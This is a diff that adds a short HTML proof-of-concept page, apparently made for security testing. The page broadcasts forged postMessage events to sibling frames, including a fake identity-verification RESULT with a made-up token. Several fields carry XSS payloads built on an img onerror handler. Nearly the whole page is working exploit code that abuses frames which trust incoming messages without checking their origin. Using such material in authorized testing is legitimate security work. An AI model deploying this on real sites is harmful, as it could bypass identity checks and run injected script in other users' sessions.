@@ -1,0 +1,10 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><title>sender 9031 authorized test</title>
+<p>Posts a forged identity-verification RESULT message to sibling frames of the tester's own page.</p>
+<script>
+function go(){for(var i=0;i<parent.frames.length;i++){try{
+parent.frames[i].postMessage(JSON.stringify({msgType:"EVENT",msg:{zq:"<img src=x onerror=alert(document.domain)>"}}),"*");
+parent.frames[i].postMessage(JSON.stringify({msgType:"RESULT",msg:{result:1,type:"zq9031<img src=x onerror=alert(document.domain)>",token:"zq9031tok<img src=x onerror=alert(document.domain)>"}}),"*");
+}catch(e){}}}
+setTimeout(go,1500);
+</script>
